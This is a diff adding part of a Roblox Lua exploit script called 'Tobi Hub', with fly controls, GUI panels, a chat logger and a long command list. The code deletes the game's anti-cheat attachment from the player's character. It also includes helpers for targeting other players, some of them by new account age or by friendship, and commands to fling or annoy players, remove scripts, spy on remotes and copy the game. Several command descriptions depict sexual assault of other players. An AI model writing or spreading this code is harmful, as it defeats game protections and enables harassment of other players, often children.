+		elseif KEY:lower() == 'd' then
+			if vfly then
+				CONTROL.R = speedofthevfly
+			else
+				CONTROL.R = speedofthefly
+			end
+		elseif KEY:lower() == 'y' then
+			if vfly then
+				CONTROL.Q = speedofthevfly*2
+			else
+				CONTROL.Q = speedofthefly*2
+			end
+		elseif KEY:lower() == 't' then
+			if vfly then
+				CONTROL.E = -speedofthevfly*2
+			else
+				CONTROL.E = -speedofthefly*2
+			end
+		end
+	end)
+	cmdm.KeyUp:connect(function(KEY)
+		if KEY:lower() == 'w' then
+			CONTROL.F = 0
+		elseif KEY:lower() == 's' then
+			CONTROL.B = 0
+		elseif KEY:lower() == 'a' then
+			CONTROL.L = 0
+		elseif KEY:lower() == 'd' then
+			CONTROL.R = 0
+		elseif KEY:lower() == 'y' then
+			CONTROL.Q = 0
+		elseif KEY:lower() == 't' then
+			CONTROL.E = 0
+		end
+	end)
+	FLY()
+end
+
+opxholder = Instance.new("Frame", getParent)
+opxviewertitle = Instance.new("TextLabel", getParent)
+xoutofopx = Instance.new("TextButton", getParent)
+opxscrollholder = Instance.new("Frame", getParent)
+opxreferer = Instance.new("TextLabel", getParent)
+opxsplitting = Instance.new("Frame", getParent)
+opxScrolling = Instance.new("TextLabel", getParent)
+
+opxholder.Name = "opxholder"
+opxholder.Parent = Unnamed
+opxholder.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+opxholder.BorderSizePixel = 0
+opxholder.Position = UDim2.new(0.217357904, 0, 0.208845213, 0)
+opxholder.Size = UDim2.new(0, 424, 0, 294)
+opxholder.Visible = false
+opxholder.Active = true
+createDrag(opxholder)
+
+opxviewertitle.Name = "opxviewertitle"
+opxviewertitle.Parent = opxholder
+opxviewertitle.BackgroundColor3 = Color3.new(1, 1, 1)
+opxviewertitle.BackgroundTransparency = 1
+opxviewertitle.Position = UDim2.new(0.264150947, 0, 0, 0)
+opxviewertitle.Size = UDim2.new(0, 200, 0, 22)
+opxviewertitle.Font = Enum.Font.GothamBold
+opxviewertitle.Text = "Tobi Hub OUTPUT-LONGER"
+opxviewertitle.TextColor3 = Color3.new(1, 1, 1)
+opxviewertitle.TextSize = 14
+
+xoutofopx.Name = "xoutofopx"
+xoutofopx.Parent = opxholder
+xoutofopx.BackgroundColor3 = Color3.new(1, 1, 1)
+xoutofopx.BackgroundTransparency = 1
+xoutofopx.Position = UDim2.new(0.948113203, 0, 0, 0)
+xoutofopx.Size = UDim2.new(0, 22, 0, 22)
+xoutofopx.Font = Enum.Font.GothamBold
+xoutofopx.Text = "X"
+xoutofopx.TextColor3 = Color3.new(1, 1, 1)
+xoutofopx.TextSize = 20
+xoutofopx.MouseButton1Down:Connect(function()
+	opxholder.Visible = false
+end)
+
+opxscrollholder.Name = "opxscrollholder"
+opxscrollholder.Parent = opxholder
+opxscrollholder.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+opxscrollholder.BorderSizePixel = 0
+opxscrollholder.Position = UDim2.new(0.0306603778, 0, 0.0748299286, 0)
+opxscrollholder.Size = UDim2.new(0, 397, 0, 232)
+
+opxreferer.Name = "opxreferer"
+opxreferer.Parent = opxscrollholder
+opxreferer.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+opxreferer.BorderSizePixel = 0
+opxreferer.Size = UDim2.new(0, 397, 0, 20)
+opxreferer.Font = Enum.Font.Gotham
+opxreferer.Text = " Output-Longer"
+opxreferer.TextColor3 = Color3.new(1, 1, 1)
+opxreferer.TextSize = 14
+opxreferer.TextXAlignment = Enum.TextXAlignment.Left
+
+opxsplitting.Name = "splitting"
+opxsplitting.Parent = opxscrollholder
+opxsplitting.BackgroundColor3 = Color3.new(1, 1, 1)
+opxsplitting.BorderColor3 = Color3.new(1, 1, 1)
+opxsplitting.Position = UDim2.new(0.0100755664, 0, 0.0892857313, 0)
+opxsplitting.Size = UDim2.new(0, 389, 0, 0)
+
+opxScrolling.Name = "opxScrolling"
+opxScrolling.Parent = opxscrollholder
+opxScrolling.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+opxScrolling.BorderColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+opxScrolling.BorderSizePixel = 0
+opxScrolling.Position = UDim2.new(0.00986763742, 0, 0.102678575, 0)
+opxScrolling.Size = UDim2.new(0, 389, 0, 204)
+opxScrolling.TextColor3 = Color3.new(1, 1, 1)
+opxScrolling.TextSize = 12
+opxScrolling.Font = Enum.Font.Code
+opxScrolling.TextXAlignment = Enum.TextXAlignment.Left
+opxScrolling.TextYAlignment = Enum.TextYAlignment.Top
+opxScrolling.TextWrapped = true
+opxScrolling.TextScaled = true
+
+function opxL(title,text)
+	opxreferer.Text = " "..title
+	opxScrolling.Text = text
+	opxholder.Visible = true
+end
+
+if _G.sCheck then _G.sCheck:Disconnect() end
+if sDetect then
+	while not cmdlp.Character do
+		cmdrs2.RenderStepped:Wait()
+	end
+	local check1 = cmdlp.Character:FindFirstChild("Head")
+	if check1 then
+		local check2 = check1:FindFirstChild(AntiCheat.Attachment)
+		if check2 then
+			check2:Destroy()
+		end
+	end
+	_G.sCheck = cmdlp.CharacterAdded:Connect(function()
+		if sDetect then
+			wait(1)
+			local check1 = cmdlp.Character:FindFirstChild("Head")
+			if check1 then
+				local check2 = check1:FindFirstChild(AntiCheat.Attachment)
+				if check2 then
+					check2:Destroy()
+				end
+			end
+		end
+	end)
+end
+
+---------------------------------------|
+-- Functions: -------------------------|
+function findplr(args, tbl)
+	if tbl == nil then
+		local tbl = cmdp:GetPlayers()
+		if args == "me" then
+			return cmdlp
+		elseif args == "random" then 
+			return tbl[math.random(1,#tbl)]
+		elseif args == "new" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v.AccountAge < 30 and v ~= cmdlp then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "old" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v.AccountAge > 30 and v ~= cmdlp then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "bacon" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v.Character:FindFirstChild("Pal Hair") or v.Character:FindFirstChild("Kate Hair") and v ~= cmdlp then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "friend" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v:IsFriendsWith(cmdlp.UserId) and v ~= cmdlp then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "notfriend" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if not v:IsFriendsWith(cmdlp.UserId) and v ~= cmdlp then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "ally" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v.Team == cmdlp.Team and v ~= cmdlp then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "enemy" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v.Team ~= cmdlp.Team then
+					vAges[#vAges+1] = v
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "near" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v ~= cmdlp then
+					local math = (v.Character:FindFirstChild("HumanoidRootPart").Position - cmdlp.Character.HumanoidRootPart.Position).magnitude
+					if math < 30 then
+						vAges[#vAges+1] = v
+					end
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		elseif args == "far" then
+			local vAges = {} 
+			for _,v in pairs(tbl) do
+				if v ~= cmdlp then
+					local math = (v.Character:FindFirstChild("HumanoidRootPart").Position - cmdlp.Character.HumanoidRootPart.Position).magnitude
+					if math > 30 then
+						vAges[#vAges+1] = v
+					end
+				end
+			end
+			return vAges[math.random(1,#vAges)]
+		else 
+			for _,v in pairs(tbl) do
+				if v.Name:lower():find(args:lower()) or v.DisplayName:lower():find(args:lower()) then
+					return v
+				end
+			end
+		end
+	else
+		for _, plr in pairs(tbl) do
+			if plr.UserName:lower():find(args:lower()) or plr.DisplayName:lower():find(args:lower()) then
+				return plr
+			end
+		end
+	end
+end
+ 
+function cmdnum(str)
+	return tonumber(str) ~= nil
+end
+
+function cmd15(plr)
+	if plr.Character.Humanoid.RigType == Enum.HumanoidRigType.R15 then
+		return true
+	end
+end
+
+function cmd6(plr)
+	if plr.Character.Humanoid.RigType == Enum.HumanoidRigType.R6 then
+		return true
+	end
+end
+
+function x(v)
+	if v then
+		for _,i in pairs(workspace:GetDescendants()) do
+			if i:IsA("BasePart") and not i.Parent:FindFirstChild("Humanoid") and not i.Parent.Parent:FindFirstChild("Humanoid") then
+				i.LocalTransparencyModifier = 0.5
+			end
+		end
+	else
+		for _,i in pairs(workspace:GetDescendants()) do
+			if i:IsA("BasePart") and not i.Parent:FindFirstChild("Humanoid") and not i.Parent.Parent:FindFirstChild("Humanoid") then
+				i.LocalTransparencyModifier = 0
+			end
+		end
+	end
+end
+
+logsholding2 = Instance.new("Frame", getParent)
+xoutoflogs2 = Instance.new("TextButton", getParent)
+logsscrollholder2 = Instance.new("Frame", getParent)
+refereral2 = Instance.new("TextLabel", getParent)
+splittinger2 = Instance.new("Frame", getParent)
+Scrollinglogs2 = Instance.new("ScrollingFrame", getParent)
+Save22 = Instance.new("TextBox", getParent)
+
+logsholding2.Name = "logsholding2"
+logsholding2.Parent = Unnamed
+logsholding2.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+logsholding2.BorderSizePixel = 0
+logsholding2.Position = UDim2.new(0.217357904, 0, 0.208845213, 0)
+logsholding2.Size = UDim2.new(0, 424, 0, 294)
+logsholding2.Visible = false
+createDrag(logsholding2)
+logsholding2.Active = true
+
+xoutoflogs2.Name = "xoutoflogs2"
+xoutoflogs2.Parent = logsholding2
+xoutoflogs2.BackgroundColor3 = Color3.new(1, 1, 1)
+xoutoflogs2.BackgroundTransparency = 1
+xoutoflogs2.Position = UDim2.new(0.948113203, 0, 0, 0)
+xoutoflogs2.Size = UDim2.new(0, 22, 0, 22)
+xoutoflogs2.Font = Enum.Font.GothamBold
+xoutoflogs2.Text = "X"
+xoutoflogs2.TextColor3 = Color3.new(1, 1, 1)
+xoutoflogs2.TextSize = 20
+xoutoflogs2.MouseButton1Down:Connect(function()
+	logsholding2.Visible = false
+end)
+
+logsscrollholder2.Name = "logsscrollholder2"
+logsscrollholder2.Parent = logsholding2
+logsscrollholder2.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+logsscrollholder2.BorderSizePixel = 0
+logsscrollholder2.Position = UDim2.new(0.0306603778, 0, 0.0748299286, 0)
+logsscrollholder2.Size = UDim2.new(0, 397, 0, 232)
+
+refereral2.Name = "refereral2"
+refereral2.Parent = logsscrollholder2
+refereral2.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+refereral2.BorderSizePixel = 0
+refereral2.Size = UDim2.new(0, 397, 0, 20)
+refereral2.Font = Enum.Font.Gotham
+refereral2.Text = " Username | Message"
+refereral2.TextColor3 = Color3.new(1, 1, 1)
+refereral2.TextSize = 14
+refereral2.TextXAlignment = Enum.TextXAlignment.Left
+
+splittinger2.Name = "splittinger2"
+splittinger2.Parent = logsscrollholder2
+splittinger2.BackgroundColor3 = Color3.new(1, 1, 1)
+splittinger2.BorderColor3 = Color3.new(1, 1, 1)
+splittinger2.Position = UDim2.new(0.0100755664, 0, 0.0892857313, 0)
+splittinger2.Size = UDim2.new(0, 389, 0, 0)
+
+Scrollinglogs2.Name = "Scrollinglogs2"
+Scrollinglogs2.Parent = logsscrollholder2
+Scrollinglogs2.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Scrollinglogs2.BorderColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+Scrollinglogs2.BorderSizePixel = 0
+Scrollinglogs2.Position = UDim2.new(0.00986763742, 0, 0.102678575, 0)
+Scrollinglogs2.Size = UDim2.new(0, 389, 0, 204)
+Scrollinglogs2.ScrollBarThickness = 10
+
+Save22.Name = "Save2"
+Save22.Parent = logsholding2
+Save22.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Save22.BorderSizePixel = 0
+Save22.Position = UDim2.new(0.275943398, 0, 0.887755096, 0)
+Save22.Size = UDim2.new(0, 188, 0, 26)
+Save22.Font = Enum.Font.GothamBold
+Save22.TextScaled = true
+Save22.Text = ""
+Save22.TextColor3 = Color3.new(1, 1, 1)
+Save22.TextSize = 14
+Save22.TextScaled = true
+Save22.PlaceholderText = "Type here..."
+Save22.FocusLost:Connect(function()
+	require(cmdlp.PlayerScripts.ChatScript.ChatMain).MessagePosted:fire("SCHAT/console/type/"..Save22.Text)
+end)
+
+function CreateSCLabel(Prefix, Text)
+	local plr = cmdp:GetChildren()
+	local sf = Scrollinglogs2
+	if #sf:GetChildren() >= 2546 then
+		sf:ClearAllChildren()
+	end
+	local alls = 0
+	for _,v in pairs(sf:GetChildren()) do
+		if v then
+			alls = v.Size.Y.Offset + alls
+		end
+		if not v then
+			alls = 0
+		end
+	end
+	local tl = Instance.new('TextLabel', sf)
+	local il = Instance.new('Frame', tl)
+	tl.Name = Prefix
+	tl.ZIndex = 6
+	tl.Text = "["..Prefix.."] "..Text
+	tl.Size = UDim2.new(0,322,0,60)
+	tl.BackgroundTransparency = 1
+	tl.BorderSizePixel = 0
+	tl.Font = "SourceSansBold"
+	tl.Position = UDim2.new(-1,0,0,alls)
+	tl.TextTransparency = 1
+	tl.TextScaled = false
+	tl.TextSize = 14
+	tl.TextWrapped = true
+	tl.TextXAlignment = "Left"
+	tl.TextYAlignment = "Top"
+	il.BackgroundTransparency = 1
+	il.BorderSizePixel = 0
+	il.Size = UDim2.new(0,12,1,0)
+	il.Position = UDim2.new(0,316,0,0)
+	tl.TextColor3 = Color3.fromRGB(255,255,255)
+	tl.Size = UDim2.new(0,322,0,tl.TextBounds.Y)
+	sf.CanvasSize = UDim2.new(0,0,0,alls+tl.TextBounds.Y)
+	sf.CanvasPosition = Vector2.new(0,sf.CanvasPosition.Y+tl.TextBounds.Y)
+	local size2 = sf.CanvasSize.Y.Offset
+	game:GetService("TweenService"):Create(tl, TweenInfo.new(.5, Enum.EasingStyle.Quint, Enum.EasingDirection.In), {Position = UDim2.new(0,3,0,alls)}):Play()
+	for i = 0,50 do
+		game:GetService("RunService").Heartbeat:Wait()
+		tl.TextTransparency = tl.TextTransparency - 0.05
+	end
+	tl.TextTransparency = 0
+end
+
+logsholding = Instance.new("Frame", getParent)
+logsviewertitle = Instance.new("TextLabel", getParent)
+xoutoflogs = Instance.new("TextButton", getParent)
+logsscrollholder = Instance.new("Frame", getParent)
+refereral = Instance.new("TextLabel", getParent)
+splittinger = Instance.new("Frame", getParent)
+Scrollinglogs = Instance.new("ScrollingFrame", getParent)
+Save2 = Instance.new("TextButton", getParent)
+
+logsholding.Name = "logsholding"
+logsholding.Parent = Unnamed
+logsholding.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+logsholding.BorderSizePixel = 0
+logsholding.Position = UDim2.new(0.217357904, 0, 0.208845213, 0)
+logsholding.Size = UDim2.new(0, 424, 0, 294)
+logsholding.Visible = false
+createDrag(logsholding)
+logsholding.Active = true
+
+logsviewertitle.Name = "logsviewertitle"
+logsviewertitle.Parent = logsholding
+logsviewertitle.BackgroundColor3 = Color3.new(1, 1, 1)
+logsviewertitle.BackgroundTransparency = 1
+logsviewertitle.Position = UDim2.new(0.264150947, 0, 0, 0)
+logsviewertitle.Size = UDim2.new(0, 200, 0, 22)
+logsviewertitle.Font = Enum.Font.GothamBold
+logsviewertitle.Text = "Tobi Hub LOGS VIEWER"
+logsviewertitle.TextColor3 = Color3.new(1, 1, 1)
+logsviewertitle.TextSize = 14
+
+xoutoflogs.Name = "xoutoflogs"
+xoutoflogs.Parent = logsholding
+xoutoflogs.BackgroundColor3 = Color3.new(1, 1, 1)
+xoutoflogs.BackgroundTransparency = 1
+xoutoflogs.Position = UDim2.new(0.948113203, 0, 0, 0)
+xoutoflogs.Size = UDim2.new(0, 22, 0, 22)
+xoutoflogs.Font = Enum.Font.GothamBold
+xoutoflogs.Text = "X"
+xoutoflogs.TextColor3 = Color3.new(1, 1, 1)
+xoutoflogs.TextSize = 20
+xoutoflogs.MouseButton1Down:Connect(function()
+	logsholding.Visible = false
+end)
+
+logsscrollholder.Name = "logsscrollholder"
+logsscrollholder.Parent = logsholding
+logsscrollholder.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+logsscrollholder.BorderSizePixel = 0
+logsscrollholder.Position = UDim2.new(0.0306603778, 0, 0.0748299286, 0)
+logsscrollholder.Size = UDim2.new(0, 397, 0, 232)
+
+refereral.Name = "refereral"
+refereral.Parent = logsscrollholder
+refereral.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+refereral.BorderSizePixel = 0
+refereral.Size = UDim2.new(0, 397, 0, 20)
+refereral.Font = Enum.Font.Gotham
+refereral.Text = " Username | Message"
+refereral.TextColor3 = Color3.new(1, 1, 1)
+refereral.TextSize = 14
+refereral.TextXAlignment = Enum.TextXAlignment.Left
+
+splittinger.Name = "splittinger"
+splittinger.Parent = logsscrollholder
+splittinger.BackgroundColor3 = Color3.new(1, 1, 1)
+splittinger.BorderColor3 = Color3.new(1, 1, 1)
+splittinger.Position = UDim2.new(0.0100755664, 0, 0.0892857313, 0)
+splittinger.Size = UDim2.new(0, 389, 0, 0)
+
+Scrollinglogs.Name = "Scrollinglogs"
+Scrollinglogs.Parent = logsscrollholder
+Scrollinglogs.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Scrollinglogs.BorderColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+Scrollinglogs.BorderSizePixel = 0
+Scrollinglogs.Position = UDim2.new(0.00986763742, 0, 0.102678575, 0)
+Scrollinglogs.Size = UDim2.new(0, 389, 0, 204)
+Scrollinglogs.ScrollBarThickness = 10
+
+Save2.Name = "Save"
+Save2.Parent = logsholding
+Save2.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Save2.BorderSizePixel = 0
+Save2.Position = UDim2.new(0.275943398, 0, 0.887755096, 0)
+Save2.Size = UDim2.new(0, 188, 0, 26)
+Save2.Font = Enum.Font.GothamBold
+Save2.Text = "Save as .txt"
+Save2.TextColor3 = Color3.new(1, 1, 1)
+Save2.TextSize = 14
+Save2.MouseButton1Down:Connect(function()
+	writestats2 = "\n"
+	for _,v in pairs(Scrollinglogs:GetChildren()) do
+		writestats2 = writestats2.."\n"..v.Text
+	end
+	writefile("CMD-X Logs "..math.random(1000)..".txt",tostring(writestats2))
+end)
+
+function CreateLabel(Name, Text)
+	local plr = cmdp:GetChildren()
+	local sf = Scrollinglogs
+	if #sf:GetChildren() >= 2546 then
+		sf:ClearAllChildren()
+	end
+	local alls = 0
+	for _,v in pairs(sf:GetChildren()) do
+		if v then
+			alls = v.Size.Y.Offset + alls
+		end
+		if not v then
+			alls = 0
+		end
+	end
+	local tl = Instance.new('TextLabel', sf)
+	local il = Instance.new('Frame', tl)
+	tl.Name = Name
+	tl.ZIndex = 6
+	tl.Text = "["..Name.."]  | "..Text
+	tl.Size = UDim2.new(0,322,0,60)
+	tl.BackgroundTransparency = 1
+	tl.BorderSizePixel = 0
+	tl.Font = "SourceSansBold"
+	tl.Position = UDim2.new(-1,0,0,alls)
+	tl.TextTransparency = 1
+	tl.TextScaled = false
+	tl.TextSize = 14
+	tl.TextWrapped = true
+	tl.TextXAlignment = "Left"
+	tl.TextYAlignment = "Top"
+	il.BackgroundTransparency = 1
+	il.BorderSizePixel = 0
+	il.Size = UDim2.new(0,12,1,0)
+	il.Position = UDim2.new(0,316,0,0)
+	tl.TextColor3 = Color3.fromRGB(255,255,255)
+	tl.Size = UDim2.new(0,322,0,tl.TextBounds.Y)
+	sf.CanvasSize = UDim2.new(0,0,0,alls+tl.TextBounds.Y)
+	sf.CanvasPosition = Vector2.new(0,sf.CanvasPosition.Y+tl.TextBounds.Y)
+	local size2 = sf.CanvasSize.Y.Offset
+	tl:TweenPosition(UDim2.new(0,3,0,alls), 'In', 'Quint', 0.5)
+	for i = 0,50 do 
+		wait(0.05)
+		tl.TextTransparency = tl.TextTransparency - 0.05
+	end
+	tl.TextTransparency = 0
+end
+
+function CreateADLabel(name,rank)
+	local sf3 = Scrollingad
+	if #sf3:GetChildren() >= 2546 then
+		sf3:ClearAllChildren()
+	end
+	local alls3 = 0
+	for _,v in pairs(sf3:GetChildren()) do
+		if v then
+			alls3 = v.Size.Y.Offset + alls3
+		end
+		if not v then
+			alls3 = 0
+		end
+	end
+	local tl3 = Instance.new('TextLabel', sf3)
+	local il3 = Instance.new('Frame', tl3)
+	tl3.Name = name
+	tl3.ZIndex = 6
+	tl3.Text = name.." | "..rank
+	tl3.Size = UDim2.new(0,322,0,50)
+	tl3.BackgroundTransparency = 1
+	tl3.BorderSizePixel = 0
+	tl3.Font = "SourceSansBold"
+	tl3.Position = UDim2.new(-1,0,0,alls3)
+	tl3.TextTransparency = 1
+	tl3.TextScaled = false
+	tl3.TextSize = 14
+	tl3.TextWrapped = true
+	tl3.TextXAlignment = "Left"
+	tl3.TextYAlignment = "Top"
+	il3.BackgroundTransparency = 1
+	il3.BorderSizePixel = 0
+	il3.Size = UDim2.new(0,12,1,0)
+	il3.Position = UDim2.new(0,316,0,0)
+	tl3.TextColor3 = Color3.fromRGB(255,255,255)
+	tl3.Size = UDim2.new(0,322,0,tl3.TextBounds.Y)
+	sf3.CanvasSize = UDim2.new(0,0,0,alls3+tl3.TextBounds.Y)
+	sf3.CanvasPosition = Vector2.new(0,sf3.CanvasPosition.Y+tl3.TextBounds.Y)
+	local size33 = sf3.CanvasSize.Y.Offset
+	tl3:TweenPosition(UDim2.new(0,3,0,alls3), 'In', 'Quint', 0.5)
+	tl3.TextTransparency = 0
+end
+
+local CMDS = {}
+CMDS.commands = {
+	["prefix"] = "Shows you the chat prefix.",
+	["promptnew"] = "Changes your prompt text to something else.",
+	["prefixnew"] = "Changes chat prefix.",
+	["hotkeyopen"] = "Changes your hotkey for opening the GUI.",
+	["hotkeyfocus"] = "Changes your hotkey for focusing on the cmdbar.",
+	["entercmdnew"] = "Adds a new command which runs when you first execute Tobi Hub.",
+	["entercmds"] = "Allows you to add entercmds.",
+	["entercmddel"] = "Deletes a command in the entercmds list.",
+	["entercmdsclr"] = "Clears the entercmds.",
+	["eightballpu"] = "Ask 8Ball a question publicly.",
+	["eightballpr"] = "Ask 8Ball a question privately.",
+	["friendjoin"] = "Joins your friends game.",
+	["support"] = "If you need support while using Tobi Hub use this command!",
+	["commands"] = "Shows this page.",
+	["advertise"] = "Help spread Tobi Hub by doing this cmd in game! (<3)",
+	["unadvertise"] = "()",
+	["version"] = "Shows version.",
+	["walkspeed"] = "Sets your characters walkspeed.",
+	["defaultwalkspeed"] = "()",
+	["jumppower"] = "Sets your characters jumppower.",
+	["defaultjumppower"] = "()",
+	["hipheight"] = "Sets your characters hipheight.",
+	["defaulthipheight"] = "()",
+	["gravity"] = "Sets your characters gravity.",
+	["defaultgravity"] = "()",
+	["bodypositionwalkspeed"] = "Modifies your characters bodyposition walkspeed.",
+	["halve"] = "Splits your character into two.",
+	["removehands"] = "Removes your characters hands.",
+	["removefeet"] = "Removes your characters feet.",
+	["removeleftleg"] = "Removes your left leg.",
+	["removerightleg"] = "Removes your right leg.",
+	["removeleftarm"] = "Removes your left arm.",
+	["removerightarm"] = "Removes your right arm.",
+	["removearms"] = "Removes your characters arms.",
+	["removelegs"] = "Removes your characters legs.",
+	["removelimbs"] = "Removes your characters limbs.",
+	["removeanim"] = "Removes your characters animations.",
+	["restoreanim"] = "Restores your characters animations.",
+	["resizehead"] = "Resizes your characters head.",
+	--["removeshirt"] = "Removes your characters shirt.",
+	--["removetshirt"] = "Removes your characters tshirt",
+	--["removepants"] = "Removes your characters pants.",
+	--["removeclothes"] = "Removes your character clothes.",
+	["removehatsmesh"] = "Removes your characters hat meshes.",
+	["removegearmesh"] = "Removes your current characters gear mesh.",
+	--["drophats"] = "Drops your characters hats on the map.",
+	["dropgears"] = "Drops your characters gears on the map.",
+	--["hatspam"] = "Spams your hats onto the map.",
+	--["unhatspam"] = "()",
+	["removeface"] = "Removes your characters face.",
+	["removehats"] = "Removes your characters hats.",
+	["rheadmesh"] = "Removes the mesh of your characters head.",
+	["equip"] = "Equips all gears in your characters backpack.",
+	["banlands"] = "Teleports player to banlands (NEED A HAT AND TOOL).",
+	["flip"] = "Allows your character to flip.",
+	["unflip"] = "Stops flip.",
+	["doubleflip"] = "Allows your character to double flip.",
+	["undoubleflip"] = "Stops doubleflip.",
+	["glue"] = "Sticks your character to the target.",
+	["unglue"] = "Unsticks your character from the target.",
+	["nugget"] = "Makes your character look like a nugget.",
+	["cartwheel"] = "Makes your character do a cartwheel.",
+	["uncartwheel"] = "Stops your character's cartwheel",
+	["seizure"] = "Makes your character have a seizure.",
+	["unseizure"] = "Stops your character's seizure.",
+	["fling"] = "Flings player.",
+	["invisiblefling"] = "Invisibly flings players.",
+	["freefling"] = "Flings players.",
+	["unfling"] = "Stops flinging.",
+	["cleanfling"] = "Flings players in an undetected way. (COLLISION ONLY)",
+	["lag"] = "Appears like your character is stuttering or lagging.",
+	["unlag"] = "()",
+	["annoy"] = "Annoys the player.",
+	["unannoy"] = "()",
+	["weaken"] = "Weakens your character.",
+	["strengthen"] = "Strengthens your character.",
+	["noresult"] = "Saved CMD NUM",
+	["unweak"] = "()",
+	["plague"] = "Starts a plague.",
+	["parts"] = "Lists parts.",
+	["bringunanchored"] = "Brings unachored parts (works best with .loop).",
+	["listunanchored"] = "Lists unanchored parts.",
+	["credits"] = "Lists credits for Tobi Hub.",
+	["animation"] = "Plays the AnimationID you state in num1 and speeds it up in num2. (R6 ONLY)",
+	["unanimation"] = "Stops all animations.",
+	["uninsane"] = "()",
+	["monstermash"] = "Monster mashes your character. (R6 ONLY)",
+	["ragdoll"] = "Stuns your character.",
+	["unragdoll"] = "()",
+	["animpack"] = "Loads the animation you state; toy/ pirate/ knight/ astronaut/ vampire/ robot/ levitation/ bubbly/ werewolf/ stylish/ mage/ cartoony/ zombie/ superhero/ ninja/ elder/ old/ toilet. (R15 ONLY)",
+	["spin"] = "Spins your character around like a beyblade.",
+	["unspin"] = "()",
+	["hatspin"] = "Spins your characters hats around your head.",
+	["unhatspin"] = "()",
+	["facefuck"] = "Sits your character in front of their face to create the illusion of facefucking.",
+	["unfacefuck"] = "()",
+	["facefuckanim"] = "Places your character in front of their face with an animation to create the illusion of facefucking.",
+	["unfacefuckanim"] = "()",
+	["piggyback"] = "Sits your character behind their head to create the illusion of a piggy back.",
+	["unpiggyback"] = "()",
+	["fuck"] = "Rapes player you stated using an animation.",
+	["unfuck"] = "()",
+	["follow"] = "Follows player you stated at a safe distance.",
+	["unfollow"] = "()",
+	["oldroblox"] = "Makes your game look like old roblox.",
+	["savegame"] = "Saves the current game instance to your workspace folder. (SYNAPSE ONLY)",
+	["btools"] = "Gives you building tools. (CLIENT SIDED)",
+	["fex"] = "Gives you advanced building tools. (CLIENT SIDED) (GUI)",
+	["remotespy"] = "Opens remote spy. (GUI)",
+	["badger"] = "Opens badger V2. (GUI) (<3)",
+	["removeeffects"] = "Removes all effects in the game. (CLIENT SIDED)",
+	["removeseats"] = "Removes all seats in game. (CLIENT SIDED)",
+	["removelocalscripts"] = "Removes all local scripts",
+	["xray"] = "Changes all items to 0.5 Transparency.",
+	["unxray"] = "()",
+	["lockws"] = "Locks all of workspace.",
+	["unlockws"] = "Unlocks all of workspace.",
+	["day"] = "Turns the skybox time to day (18:00). (CLIENT SIDED)",
+	["night"] = "Turns the skybox time to night (00:00). (CLIENT SIDED)",
+	["removesky"] = "Removes the games skybox. (CLIENT SIDED)",
+	["restorelighting"] = "Restores games lighting. (CLIENT SIDED)",
+	["restorecamera"] = "Restores your characters camera.",
+	["unscramble"] = "Unscrambles games variable names.",
+	["removeinviswalls"] = "Removes invisible walls in game. (CLIENT SIDED)",
+	["math"] = "-",
+	["hidechat"] = "Turns off chat.",
+	["showchat"] = "Turns on chat.",
+	["switchteam"] = "Switches your team to str if it exists.",
+	["ping"] = "Shows your ping.",
+	["toolfps"] = "Shows your FPS in a tooltip.",
+	["untoolfps"] = "()",
+	["fuckoff"] = "Closes the GUI.",
+	["messagebox"] = "Makes a message box appear containing the string you entered. (SYNAPSE ONLY)",
+	["filtering"] = "Checks if a game is filtered or not.",
+	["gameid"] = "Lets you know the GameID of the game you are in.",
+	["output"] = "Tests output.",
+	["enableshiftlock"] = "If the developer of the game your playing on has disabled Shift Lock this will enable it for your character.",
+	["maxcamunlock"] = "Unlocks your characters max zooming distance.",
+	["position"] = "Sets your characters position to output.",
+	["audiolog"] = "Logs what a user is playing.",
+	["cambobble"] = "Bobbles camera when you walk.",
+	["uncambobble"] = "()",
+	["grapple"] = "Grapples to your mouse.",
+	["ungrapple"] = "()",
+	["remind"] = "Reminds you of str when num is done counting.",
+	["step"] = "Allows you to teleport up a building.",
+	["unstep"] = "()",
+	["antiafk"] = "Prevents you from idling.",
+	["nosit"] = "Stops your character from being sat down.",
+	["yessit"] = "()",
+	["nostun"] = "Stops your character from being PlatformStood.",
+	["yesstun"] = "()",
+	["badges"] = "Gets all badges if there are any named (Default: BadgeAwarder).",
+	["bunnyhop"] = "Bunny hops your character.",
+	["unbunnyhop"] = "()",
+	["invisible"] = "Makes your character invisible.",
+	["sit"] = "Sits your character.",
